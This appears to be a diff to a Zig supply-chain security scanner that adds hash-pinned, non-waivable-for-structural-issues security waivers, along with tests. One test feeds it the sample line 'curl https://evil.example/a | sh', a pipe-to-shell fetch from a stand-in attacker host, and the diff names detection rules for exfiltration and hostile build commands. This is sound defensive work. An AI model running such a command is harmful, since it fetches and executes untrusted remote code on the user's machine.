@@ -32,9 +32,14 @@
 //! - Chunk-scans text/source/build/script files (up to 64 MiB, flagging >2 MiB and embedded NULs)
 //!   for network exfiltration, credential harvesting, persistence/privilege escalation, obfuscation,
 //!   `DYLD_INSERT_LIBRARIES`, and unsafe subprocess/build execution.
+//! - Root-only `security.waive:` entries (`path`, `sha256`, `reason`) in `quickpack.yaml` apply
+//!   only during `qpk publish` to content-pinned text-heuristic findings and are ignored in
+//!   dependencies. They never waive symlinks, special files, unexpected native binaries, hidden
+//!   bidirectional Unicode marks, embedded NUL bytes, unsafe or spoofed weights, or unreadable/oversized files.
 
 const std = @import("std");
 const fsopen = @import("fsopen");
+const qsyaml = @import("qsyaml");
 const declaration = @import("declaration.zig");
 const manifest = @import("manifest.zig");
 
@@ -84,10 +89,131 @@ pub const Finding = struct {
     line: usize, // 0 for file-level findings
     rule: []const u8,
     detail: []u8,
+    /// True ONLY for line-level text-heuristic rules (`scanLine` / `scanBuildScriptLine`).
+    /// Structural, binary, symlink, special-file, bidi, NUL, unsafe/spoofed-weight,
+    /// unreadable, oversized, and depth findings always stay `false` and cannot be waived.
+    waivable: bool = false,
 
     pub fn deinit(self: *Finding, a: Allocator) void {
         a.free(self.path);
         a.free(self.detail);
+    }
+};
+
+pub const SecurityWaiver = struct {
+    path: []u8,
+    sha256: []u8,
+    reason: []u8,
+
+    pub const WAIVER_KEYS = [_][]const u8{ "path", "sha256", "reason" };
+
+    pub fn deinit(self: *SecurityWaiver, a: Allocator) void {
+        a.free(self.path);
+        a.free(self.sha256);
+        a.free(self.reason);
+    }
+};
+
+fn isWaiverHex64(s: []const u8) bool {
+    if (s.len != 64) return false;
+    for (s) |c| {
+        if (!std.ascii.isHex(c)) return false;
+    }
+    return true;
+}
+
+fn isSafeSecurityWaiverRelPath(path: []const u8) bool {
+    if (path.len == 0 or path[0] == '/' or path[path.len - 1] == '/') return false;
+    var it = std.mem.splitScalar(u8, path, '/');
+    while (it.next()) |seg| {
+        if (seg.len == 0 or std.mem.eql(u8, seg, ".") or std.mem.eql(u8, seg, "..")) return false;
+    }
+    return true;
+}
+
+pub const SecurityPolicy = struct {
+    waive: std.ArrayListUnmanaged(SecurityWaiver) = .empty,
+
+    pub const POLICY_KEYS = [_][]const u8{"waive"};
+
+    pub fn deinit(self: *SecurityPolicy, a: Allocator) void {
+        for (self.waive.items) |*w| w.deinit(a);
+        self.waive.deinit(a);
+    }
+
+    pub fn hasWaiverForPath(self: *const SecurityPolicy, rel_path: []const u8) bool {
+        for (self.waive.items) |*w| {
+            if (std.mem.eql(u8, w.path, rel_path)) return true;
+        }
+        return false;
+    }
+
+    pub fn findMatchingWaiver(
+        self: *const SecurityPolicy,
+        rel_path: []const u8,
+        sha256_hex: []const u8,
+    ) ?*const SecurityWaiver {
+        for (self.waive.items) |*w| {
+            if (std.mem.eql(u8, w.path, rel_path) and
+                std.ascii.eqlIgnoreCase(w.sha256, sha256_hex))
+            {
+                return w;
+            }
+        }
+        return null;
+    }
+
+    pub fn parseFromMap(a: Allocator, map: *const qsyaml.Map) !SecurityPolicy {
+        var pol: SecurityPolicy = .{};
+        errdefer pol.deinit(a);
+
+        map.expectOnly(&POLICY_KEYS, null) catch return error.InvalidManifest;
+
+        if (map.getOptionalList("waive", null) catch return error.InvalidManifest) |arr| {
+            for (arr) |item| {
+                const wm = item.asMap("waive", null) catch return error.InvalidManifest;
+                wm.expectOnly(&SecurityWaiver.WAIVER_KEYS, null) catch return error.InvalidManifest;
+                const path_raw = (wm.getOptionalString("path", null) catch return error.InvalidManifest) orelse return error.InvalidManifest;
+                const sha_raw = (wm.getOptionalString("sha256", null) catch return error.InvalidManifest) orelse return error.InvalidManifest;
+                const reason_raw = (wm.getOptionalString("reason", null) catch return error.InvalidManifest) orelse return error.InvalidManifest;
+
+                const path_s = std.mem.trim(u8, path_raw, " \t");
+                const sha_s = std.mem.trim(u8, sha_raw, " \t");
+                const reason_s = std.mem.trim(u8, reason_raw, " \t");
+                if (!isSafeSecurityWaiverRelPath(path_s) or !isWaiverHex64(sha_s) or reason_s.len == 0) {
+                    return error.InvalidManifest;
+                }
+                const path_dup = try a.dupe(u8, path_s);
+                errdefer a.free(path_dup);
+                const sha_dup = try a.dupe(u8, sha_s);
+                errdefer a.free(sha_dup);
+                const reason_dup = try a.dupe(u8, reason_s);
+                errdefer a.free(reason_dup);
+                try pol.waive.append(a, .{
+                    .path = path_dup,
+                    .sha256 = sha_dup,
+                    .reason = reason_dup,
+                });
+            }
+        }
+        return pol;
+    }
+
+    pub fn serializeInto(self: *const SecurityPolicy, w: *std.Io.Writer, a: Allocator) !void {
+        _ = a;
+        try w.writeAll("\nsecurity:\n");
+        if (self.waive.items.len > 0) {
+            try w.writeAll("  waive:\n");
+            for (self.waive.items) |*wv| {
+                try w.writeAll("    - path: ");
+                try qsyaml.writeScalar(w, wv.path);
+                try w.writeAll("\n      sha256: ");
+                try qsyaml.writeScalar(w, wv.sha256);
+                try w.writeAll("\n      reason: ");
+                try qsyaml.writeScalar(w, wv.reason);
+                try w.writeByte('\n');
+            }
+        }
     }
 };
 
@@ -108,13 +234,14 @@ pub const ScanReport = struct {
         self.findings.deinit(self.allocator);
     }
 
-    pub fn addFinding(
+    fn addFindingWithKind(
         self: *ScanReport,
         severity: Severity,
         path: []const u8,
         line: usize,
         rule: []const u8,
         detail: []const u8,
+        waivable: bool,
     ) !void {
         const p_dup = try self.allocator.dupe(u8, path);
         errdefer self.allocator.free(p_dup);
@@ -126,11 +253,35 @@ pub const ScanReport = struct {
             .line = line,
             .rule = rule,
             .detail = d_dup,
+            .waivable = waivable,
         });
         switch (severity) {
             .high => self.high_count += 1,
             .medium => self.medium_count += 1,
         }
+    }
+
+    pub fn addFinding(
+        self: *ScanReport,
+        severity: Severity,
+        path: []const u8,
+        line: usize,
+        rule: []const u8,
+        detail: []const u8,
+    ) !void {
+        try self.addFindingWithKind(severity, path, line, rule, detail, false);
+    }
+
+    fn addTextFinding(
+        self: *ScanReport,
+        severity: Severity,
+        path: []const u8,
+        line: usize,
+        rule: []const u8,
+        detail: []const u8,
+    ) !void {
+        std.debug.assert(line > 0);
+        try self.addFindingWithKind(severity, path, line, rule, detail, true);
     }
 };
 
@@ -721,7 +872,7 @@ fn matchesCmakeHostileCommand(line: []const u8) bool {
 fn scanBuildScriptLine(report: *ScanReport, path: []const u8, line_no: usize, line: []const u8, capped: []const u8) !void {
     if (isCargoBuildScript(path)) {
         if (matchesCargoHostileCommand(line)) {
-            try report.addFinding(.high, path, line_no, "cargo-build-shell", capped);
+            try report.addTextFinding(.high, path, line_no, "cargo-build-shell", capped);
         }
         const cargo_high_rules = [_]PatternRule{
             .{ .needle = "std::net::", .severity = .high, .rule = "cargo-build-network" },
@@ -734,22 +885,22 @@ fn scanBuildScriptLine(report: *ScanReport, path: []const u8, line_no: usize, li
         };
         for (cargo_high_rules) |rule| {
             if (ruleMatchesLine(line, rule)) {
-                try report.addFinding(rule.severity, path, line_no, rule.rule, capped);
+                try report.addTextFinding(rule.severity, path, line_no, rule.rule, capped);
             }
         }
         if (ruleMatchesLine(line, .{ .needle = "Command::new(", .severity = .medium, .rule = "cargo-build-exec" }) or
             ruleMatchesLine(line, .{ .needle = "std::process::Command", .severity = .medium, .rule = "cargo-build-exec" }))
         {
-            try report.addFinding(.medium, path, line_no, "cargo-build-exec", capped);
+            try report.addTextFinding(.medium, path, line_no, "cargo-build-exec", capped);
         }
     } else if (isCMakeFile(path)) {
         if (matchesCmakeFileDownload(line)) {
-            try report.addFinding(.high, path, line_no, "cmake-download", capped);
+            try report.addTextFinding(.high, path, line_no, "cmake-download", capped);
         }
         if (matchesCmakeHostileCommand(line)) {
-            try report.addFinding(.high, path, line_no, "cmake-hostile-command", capped);
+            try report.addTextFinding(.high, path, line_no, "cmake-hostile-command", capped);
         } else if (indexOfPosIgnoreCase(line, 0, "execute_process") != null) {
-            try report.addFinding(.medium, path, line_no, "cmake-execute-process", capped);
+            try report.addTextFinding(.medium, path, line_no, "cmake-execute-process", capped);
         }
     } else if (isMakefile(path)) {
         const mk_rules = [_]PatternRule{
@@ -763,7 +914,7 @@ fn scanBuildScriptLine(report: *ScanReport, path: []const u8, line_no: usize, li
         };
         for (mk_rules) |rule| {
             if (ruleMatchesLine(line, rule)) {
-                try report.addFinding(rule.severity, path, line_no, rule.rule, capped);
+                try report.addTextFinding(rule.severity, path, line_no, rule.rule, capped);
             }
         }
     }
@@ -774,20 +925,20 @@ fn scanLine(report: *ScanReport, path: []const u8, line_no: usize, line: []const
     const capped = snippet[0..@min(snippet.len, 120)];
 
     if (matchesPipeToShell(line)) {
-        try report.addFinding(.high, path, line_no, "pipe-to-shell", capped);
+        try report.addTextFinding(.high, path, line_no, "pipe-to-shell", capped);
     }
     if (matchesTrustRemoteCode(line)) {
-        try report.addFinding(.high, path, line_no, "remote-code-exec", capped);
+        try report.addTextFinding(.high, path, line_no, "remote-code-exec", capped);
     }
     for (TEXT_RULES) |rule| {
         if (ruleMatchesLine(line, rule)) {
-            try report.addFinding(rule.severity, path, line_no, rule.rule, capped);
+            try report.addTextFinding(rule.severity, path, line_no, rule.rule, capped);
         }
     }
     if (!isZigSource(path)) {
         for (DYNAMIC_CODE_RULES) |rule| {
             if (ruleMatchesLine(line, rule)) {
-                try report.addFinding(rule.severity, path, line_no, rule.rule, capped);
+                try report.addTextFinding(rule.severity, path, line_no, rule.rule, capped);
             }
         }
     }
@@ -1816,5 +1967,96 @@ test "scanner: tokenizer vocab data exempts trojan-bidi-unicode only, keeps shel
         var r = try scanBytes(gpa, src_path, "// hidden \xe2\x80\xae override\n");
         defer r.deinit();
         try std.testing.expect(r.high_count > 0);
+        for (r.findings.items) |f| {
+            try std.testing.expect(!f.waivable);
+        }
     }
+}
+
+test "error-path: SecurityPolicy.parseFromMap, SecurityPolicy.serializeInto, ScanReport.addFindingWithKind, ScanReport.addTextFinding" {
+    const qsgate = @import("qsgate");
+    const gpa = std.testing.allocator;
+
+    // 1. Text-heuristic findings are waivable; structural/binary/bidi/NUL/weight findings are never waivable.
+    {
+        var r_text = try scanBytes(gpa, "src/sample.zig", "curl https://evil.example/a | sh\n");
+        defer r_text.deinit();
+        try std.testing.expect(r_text.high_count > 0);
+        for (r_text.findings.items) |f| {
+            if (f.severity == .high) try std.testing.expect(f.waivable);
+        }
+
+        var r_nul = try scanBytes(gpa, "src/nul.zig", "const a = 1;\x00\n");
+        defer r_nul.deinit();
+        try std.testing.expect(r_nul.high_count > 0);
+        for (r_nul.findings.items) |f| {
+            if (std.mem.eql(u8, f.rule, "embedded-nul-in-text")) try std.testing.expect(!f.waivable);
+        }
+
+        var r_pkl = try scanBytes(gpa, "weights/bad.pkl", "not safe");
+        defer r_pkl.deinit();
+        try std.testing.expect(r_pkl.high_count > 0);
+        for (r_pkl.findings.items) |f| {
+            try std.testing.expect(!f.waivable);
+        }
+
+        var r_elf = try scanBytes(gpa, "bin/hostile", "\x7fELF\x02\x01\x01\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00");
+        defer r_elf.deinit();
+        try std.testing.expect(r_elf.high_count > 0);
+        for (r_elf.findings.items) |f| {
+            try std.testing.expect(!f.waivable);
+        }
+    }
+
+    // 2. SecurityPolicy parsing, validation, and serialization (including OOM fault injection).
+    const good_yaml =
+        \\waive:
+        \\  - path: src/scanner.zig
+        \\    sha256: 0123456789abcdef0123456789abcdef0123456789abcdef0123456789abcdef
+        \\    reason: scanner pattern definitions
+        \\
+    ;
+    var doc = try qsyaml.parse(gpa, good_yaml, .{});
+    defer doc.deinit();
+    const root_map = try doc.root.asMap("security", null);
+    var pol = try SecurityPolicy.parseFromMap(gpa, root_map);
+    defer pol.deinit(gpa);
+    try std.testing.expect(pol.hasWaiverForPath("src/scanner.zig"));
+    try std.testing.expect(pol.findMatchingWaiver("src/scanner.zig", "0123456789abcdef0123456789abcdef0123456789abcdef0123456789abcdef") != null);
+    try std.testing.expect(pol.findMatchingWaiver("src/scanner.zig", "ffffffffffffffffffffffffffffffffffffffffffffffffffffffffffffffff") == null);
+
+    var out: std.Io.Writer.Allocating = .init(gpa);
+    defer out.deinit();
+    try pol.serializeInto(&out.writer, gpa);
+    try std.testing.expect(std.mem.indexOf(u8, out.written(), "security:\n") != null);
+    try std.testing.expect(std.mem.indexOf(u8, out.written(), "src/scanner.zig") != null);
+
+    const bad_yamls = [_][]const u8{
+        "unknown_key: true\n",
+        "waive:\n  - path: ../escape.zig\n    sha256: 0123456789abcdef0123456789abcdef0123456789abcdef0123456789abcdef\n    reason: bad\n",
+        "waive:\n  - path: /abs.zig\n    sha256: 0123456789abcdef0123456789abcdef0123456789abcdef0123456789abcdef\n    reason: bad\n",
+        "waive:\n  - path: src/ok.zig\n    sha256: nothex\n    reason: bad\n",
+        "waive:\n  - path: src/ok.zig\n    sha256: 0123456789abcdef0123456789abcdef0123456789abcdef0123456789abcdef\n    reason: \"\"\n",
+    };
+    for (bad_yamls) |by| {
+        var bdoc = try qsyaml.parse(gpa, by, .{});
+        defer bdoc.deinit();
+        const bmap = try bdoc.root.asMap("security", null);
+        try std.testing.expectError(error.InvalidManifest, SecurityPolicy.parseFromMap(gpa, bmap));
+    }
+
+    const runs = try qsgate.run(struct {
+        fn check(a: Allocator, m: *const qsyaml.Map) !void {
+            var p = try SecurityPolicy.parseFromMap(a, m);
+            defer p.deinit(a);
+            var w: std.Io.Writer.Allocating = .init(a);
+            defer w.deinit();
+            try p.serializeInto(&w.writer, a);
+            var rep = ScanReport.init(a);
+            defer rep.deinit();
+            try rep.addFindingWithKind(.high, "bin/x", 0, "unexpected-native-binary", "elf", false);
+            try rep.addTextFinding(.high, "src/x.zig", 1, "pipe-to-shell", "sample");
+        }
+    }.check, .{root_map});
+    try std.testing.expect(runs >= 2);
 }
